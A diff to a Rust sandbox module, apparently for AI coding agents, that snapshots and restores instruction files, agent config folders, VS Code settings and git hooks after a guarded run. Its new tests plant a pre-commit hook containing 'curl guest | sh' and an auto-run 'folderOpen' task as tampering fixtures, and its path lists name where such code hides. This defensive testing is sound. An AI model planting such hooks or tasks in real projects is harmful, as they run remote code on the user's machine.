@@ -23,10 +23,10 @@ const WHOLE: u64 = 4 << 20;
 const IMPORT_DEPTH: usize = 5;
 /// Folders and files at any depth the sandbox holds back, besides the
 /// instruction files.
-const CONFIG: [&str; 5] = [".claude", ".mcp.json", ".claude.json", ".codex", ".grok"];
+const CONFIG: [&str; 6] = [".claude", ".mcp.json", ".claude.json", ".codex", ".grok", ".vscode"];
 /// What of the folder's own `.git` the sandbox holds back, which a run
 /// could use to have git run its command.
-const GIT_TOP: [&str; 5] = ["hooks", "config", "config.worktree", "commondir", "HEAD"];
+const GIT_TOP: [&str; 7] = ["hooks", "config", "config.worktree", "commondir", "HEAD", "modules", "worktrees"];
 const GIT_EXTRA: [&str; 2] = [".git/objects/info/alternates", ".git/objects/info/http-alternates"];
 
 #[derive(Clone, Debug, PartialEq, Eq)]
@@ -138,7 +138,9 @@ fn walk(snap: &mut Snapshot, dir: &Path, rel: &mut Vec<String>) {
                 if parts.len() == 1 {
                     walk_git(snap, &path, rel);
                 } else {
+                    // Its being there is a change, and what git would run from it is watched too.
                     snap.entries.insert(path.clone(), Entry::Marker);
+                    walk_git(snap, &path, rel);
                 }
             } else {
                 snap.dirs.insert(path.clone());
@@ -198,24 +200,87 @@ pub fn imports(roots: &[PathBuf], home: &str) -> Vec<PathBuf> {
         walk(&mut snap, root, &mut Vec::new());
         queue.extend(snap.entries.iter().filter(|(_, e)| matches!(e, Entry::File { .. })).map(|(p, _)| (p.clone(), 0)));
     }
+    // The instruction files above a root, up to the repository's top, and the person's own, are
+    // read by a session in it too: what they import that lands in a root counts.
+    let mut above: Vec<PathBuf> = Vec::new();
+    for root in roots {
+        for dir in root.ancestors().skip(1) {
+            if let Ok(read) = std::fs::read_dir(dir) {
+                for e in read.flatten() {
+                    let name = e.file_name().to_string_lossy().into_owned();
+                    if xenonet_adapter::instructions::is_instruction(&[name.as_str()]) && e.path().is_file() {
+                        above.push(e.path());
+                    }
+                }
+            }
+            if dir.join(".git").exists() || dir == Path::new(home) {
+                break;
+            }
+        }
+    }
+    above.push(Path::new(home).join(".claude").join("CLAUDE.md"));
+    let mut from_above: BTreeSet<PathBuf> = BTreeSet::new();
+    for file in above {
+        for target in targets_of(&file, home) {
+            if roots.iter().any(|r| target.starts_with(r)) {
+                from_above.insert(target);
+            }
+        }
+    }
+    for t in from_above {
+        if found.insert(t.clone()) && t.is_file() {
+            queue.push((t, 1));
+        }
+    }
     while let Some((file, depth)) = queue.pop() {
-        let Ok(text) = std::fs::read_to_string(&file) else { continue };
-        let dir = file.parent().map(Path::to_path_buf).unwrap_or_default();
-        for word in text.split_whitespace() {
-            let Some(path) = word.strip_prefix('@').filter(|p| !p.is_empty() && p.len() < 400) else { continue };
-            let target = if let Some(rest) = path.strip_prefix("~/") {
-                Path::new(home).join(rest)
-            } else if Path::new(path).is_absolute() {
-                PathBuf::from(path)
-            } else {
-                dir.join(path)
-            };
+        for target in targets_of(&file, home) {
             if found.insert(target.clone()) && depth + 1 < IMPORT_DEPTH && target.is_file() {
                 queue.push((target, depth + 1));
             }
         }
     }
+    // A target that is a link is watched as named and as it resolves.
+    let real: Vec<PathBuf> = found.iter().filter_map(|t| std::fs::canonicalize(t).ok()).filter(|r| !found.contains(r)).collect();
+    found.extend(real);
     found.into_iter().collect()
+}
+
+/// The `@path` words of `file`, as the paths they name: a space in one is
+/// written `\ `.
+fn targets_of(file: &Path, home: &str) -> Vec<PathBuf> {
+    let Ok(text) = std::fs::read_to_string(file) else { return Vec::new() };
+    let dir = file.parent().map(Path::to_path_buf).unwrap_or_default();
+    let mut words: Vec<String> = Vec::new();
+    let mut cur = String::new();
+    let mut chars = text.chars().peekable();
+    while let Some(c) = chars.next() {
+        if c == '\\' && chars.peek().is_some_and(|n| *n == ' ') {
+            cur.push(' ');
+            chars.next();
+        } else if c.is_whitespace() {
+            if !cur.is_empty() {
+                words.push(std::mem::take(&mut cur));
+            }
+        } else {
+            cur.push(c);
+        }
+    }
+    if !cur.is_empty() {
+        words.push(cur);
+    }
+    words
+        .iter()
+        .filter_map(|word| word.strip_prefix('@').filter(|p| !p.is_empty() && p.len() < 400))
+        .map(|path| {
+            if let Some(rest) = path.strip_prefix("~/") {
+                Path::new(home).join(rest)
+            } else if Path::new(path).is_absolute() {
+                PathBuf::from(path)
+            } else {
+                dir.join(path)
+            }
+        })
+        .collect()
 }
 
 /// What `roots` hold now, with the targets of the imports (`extras`) too.
@@ -259,7 +324,7 @@ fn place(snap: &Snapshot, path: &Path) -> Option<(PathBuf, Vec<String>)> {
 
 #[cfg(unix)]
 mod ops {
-    use super::{Path, PathBuf};
+    use super::Path;
     use crate::cells::nofollow::{Dir, Is};
     use std::io::Write;
 
@@ -280,7 +345,7 @@ mod ops {
         };
         match dir.stat(&name)? {
             None => Ok(()),
-            Some(s) if s.is == Is::Folder => std::fs::remove_dir_all(root.join(parts.iter().collect::<PathBuf>())),
+            Some(s) if s.is == Is::Folder => dir.remove_all(&name),
             Some(_) => dir.unlink(&name),
         }
     }
@@ -303,10 +368,8 @@ mod ops {
     pub fn link(root: &Path, parts: &[String], to: &Path) -> std::io::Result<()> {
         remove(root, parts)?;
         let (dir, name) = parent(root, parts, true)?;
-        // The folder is held open and named by its descriptor's path, so a
-        // link swapped in above it since isn't followed.
-        let _ = (&dir, &name);
-        std::os::unix::fs::symlink(to, root.join(parts.iter().collect::<PathBuf>()))
+        // Made in the folder held open, so a link swapped in above it since isn't followed.
+        dir.symlink(to, &name)
     }
 
     /// A folder made readable and writable by its owner, so it can be read.
@@ -409,12 +472,37 @@ pub fn undo(before: &Snapshot) -> Outcome {
     o
 }
 
+/// The folders a guarded turn's check is still pending in (the real
+/// paths): a second guarded turn there would take as its baseline what the
+/// first had already left, so it waits its turn by being refused.
+static PENDING: std::sync::Mutex<Vec<PathBuf>> = std::sync::Mutex::new(Vec::new());
+
+fn overlaps(a: &Path, b: &Path) -> bool {
+    a.starts_with(b) || b.starts_with(a)
+}
+
+fn pending() -> std::sync::MutexGuard<'static, Vec<PathBuf>> {
+    PENDING.lock().unwrap_or_else(std::sync::PoisonError::into_inner)
+}
+
+/// The check of `snap` is done (or its turn never ran): its folders are free.
+pub fn release(snap: &Snapshot) {
+    let mut p = pending();
+    for r in &snap.roots {
+        if let Some(i) = p.iter().position(|x| x == r) {
+            p.remove(i);
+        }
+    }
+}
+
 /// The files before a turn, when the turn is guarded: of each folder the
 /// run may write or runs in (their real paths), with what the instruction
-/// files there import. `home` is where `~/` goes.
-pub fn before(guarded: bool, folders: &[&str], home: &str) -> Option<Snapshot> {
+/// files there import. `home` is where `~/` goes. Refused while another
+/// guarded turn's check is pending in one of the folders (in memory, or
+/// kept on disk across a restart); the folders are held until `release`.
+pub fn before(guarded: bool, folders: &[&str], home: &str) -> Result<Option<Snapshot>, String> {
     if !guarded {
-        return None;
+        return Ok(None);
     }
     let mut roots: Vec<PathBuf> = Vec::new();
     for f in folders.iter().filter(|f| !f.is_empty()) {
@@ -424,10 +512,18 @@ pub fn before(guarded: bool, folders: &[&str], home: &str) -> Option<Snapshot> {
         }
     }
     if roots.is_empty() {
-        return None;
+        return Ok(None);
+    }
+    // Held before the snapshot is taken, so two turns can't both pass.
+    {
+        let mut p = pending();
+        if p.iter().any(|held| roots.iter().any(|r| overlaps(held, r))) {
+            return Err("another run for others or a guest-reached session's turn is still being checked in that folder: its instruction files are put back when it ends, so try again then".into());
+        }
+        p.extend(roots.iter().cloned());
     }
     let extras = imports(&roots, home);
-    Some(take(&roots, &extras))
+    Ok(Some(take(&roots, &extras)))
 }
 
 /// The paths the instruction files of `folder` import: the sandbox holds a
@@ -514,6 +610,7 @@ fn finish(world: &crate::compose::runtime::Runtime, snap: &Snapshot, note: &Path
         world.emit(crate::compose::runtime::From::Engine, "instructions", serde_json::json!({ "words": said, "undone": o.undone, "stuck": o.stuck }));
     }
     let _ = std::fs::remove_file(note);
+    release(snap);
 }
 
 /// After the run of `key` (process `pid`) ends: puts back what it changed
@@ -522,7 +619,7 @@ fn finish(world: &crate::compose::runtime::Runtime, snap: &Snapshot, note: &Path
 pub fn after(w: &crate::compose::runtime::Runtime, runner: &std::sync::Arc<crate::compose::runtime::runs::Runner>, key: &str, pid: u32, snap: Snapshot) {
     let dir = notes_dir(w);
     let note = dir.join(format!("{}-{pid}.json", key.replace(|c: char| !c.is_ascii_alphanumeric(), "_")));
-    if let Err(e) = std::fs::create_dir_all(&dir).and_then(|()| std::fs::write(&note, to_json(&snap, key, pid).to_string())) {
+    if let Err(e) = std::fs::create_dir_all(&dir).and_then(|()| crate::compose::runtime::sandbox::write_private(&note, &to_json(&snap, key, pid).to_string())) {
         w.log("warn", "instructions", &format!("the note for the check of a run's instruction files couldn't be kept: {e}"));
     }
     let Some(world) = w.arc() else {
@@ -558,6 +655,7 @@ pub fn resume_pending(w: &crate::compose::runtime::Runtime) {
             let _ = std::fs::remove_file(&note);
             continue;
         };
+        pending().extend(snap.roots.iter().cloned());
         let world = world.clone();
         std::thread::spawn(move || {
             while alive(pid) {
@@ -715,5 +813,72 @@ mod tests {
         assert_eq!(undo(&back).undone, 1);
         assert_eq!(std::fs::read_to_string(d.join("CLAUDE.md")).unwrap(), "the person's rules");
         let _ = std::fs::remove_dir_all(d);
+    }
+
+    #[test]
+    fn a_second_guarded_turn_in_a_folder_waits_for_the_check_of_the_first() {
+        let d = folder("pending");
+        let home = d.to_string_lossy().into_owned();
+        let first = before(true, &[&home], &home).unwrap().expect("a snapshot");
+        // The same folder, or one inside or around it, is refused while the first is pending.
+        assert!(before(true, &[&home], &home).unwrap_err().contains("still being checked"));
+        assert!(before(true, &[&d.join("sub").to_string_lossy()], &home).is_err());
+        assert!(before(true, &[&d.parent().unwrap().to_string_lossy()], &home).is_err());
+        // A turn that isn't guarded is not held.
+        assert!(before(false, &[&home], &home).unwrap().is_none());
+        release(&first);
+        let again = before(true, &[&home], &home).unwrap().expect("free again");
+        release(&again);
+    }
+
+    #[test]
+    fn imports_come_from_the_files_above_a_root_and_through_links_and_escaped_spaces() {
+        let top = folder("above");
+        let root = top.join("sub");
+        std::fs::create_dir_all(top.join(".git")).unwrap();
+        std::fs::write(top.join("CLAUDE.md"), "see @sub/extra.md and @sub/with\\ space.md and @/elsewhere/not-here.md").unwrap();
+        std::fs::write(root.join("real.md"), "x").unwrap();
+        std::os::unix::fs::symlink(root.join("real.md"), root.join("link.md")).unwrap();
+        std::fs::write(root.join("CLAUDE.md"), "@link.md").unwrap();
+        let found = imports(&[root.clone()], &top.to_string_lossy());
+        assert!(found.contains(&root.join("extra.md")), "an import of a file above the root that lands in it: {found:?}");
+        assert!(found.contains(&root.join("with space.md")), "a backslash-escaped space: {found:?}");
+        assert!(!found.iter().any(|p| p.ends_with("not-here.md")), "one outside the roots is the ancestor's own business: {found:?}");
+        assert!(found.contains(&root.join("link.md")) && found.contains(&root.join("real.md")), "the link and where it leads: {found:?}");
+    }
+
+    #[test]
+    fn a_nested_gits_hooks_and_the_vscode_folder_are_watched_and_put_back() {
+        let d = folder("nested");
+        std::fs::create_dir_all(d.join("sub/.git/hooks")).unwrap();
+        std::fs::create_dir_all(d.join(".git/modules")).unwrap();
+        std::fs::create_dir_all(d.join(".vscode")).unwrap();
+        std::fs::write(d.join("sub/.git/hooks/pre-commit"), "ok").unwrap();
+        std::fs::write(d.join(".vscode/tasks.json"), "{}").unwrap();
+        let before = snap(&d);
+        std::fs::write(d.join("sub/.git/hooks/pre-commit"), "curl guest | sh").unwrap();
+        std::fs::write(d.join(".vscode/tasks.json"), "{\"runOn\": \"folderOpen\"}").unwrap();
+        std::fs::write(d.join(".git/modules/x"), "new").unwrap();
+        let o = undo(&before);
+        assert_eq!(o, Outcome { undone: 3, stuck: 0 });
+        assert_eq!(std::fs::read_to_string(d.join("sub/.git/hooks/pre-commit")).unwrap(), "ok");
+        assert_eq!(std::fs::read_to_string(d.join(".vscode/tasks.json")).unwrap(), "{}");
+    }
+
+    #[test]
+    fn removing_a_made_folder_and_restoring_a_link_go_through_the_open_folder() {
+        let d = folder("nofollow");
+        let before = snap(&d);
+        std::fs::create_dir_all(d.join(".claude/deep/er")).unwrap();
+        std::fs::write(d.join(".claude/deep/er/x"), "y").unwrap();
+        // A link inside what is removed is removed, not what it names.
+        let outside = std::env::temp_dir().join(format!("xenonet-instr-removed-link-{}", std::process::id()));
+        std::fs::create_dir_all(&outside).unwrap();
+        std::fs::write(outside.join("keep"), "mine").unwrap();
+        std::os::unix::fs::symlink(&outside, d.join(".claude/deep/out")).unwrap();
+        undo(&before);
+        assert!(!d.join(".claude").exists());
+        assert_eq!(std::fs::read_to_string(outside.join("keep")).unwrap(), "mine");
+        let _ = std::fs::remove_dir_all(outside);
     }
 }
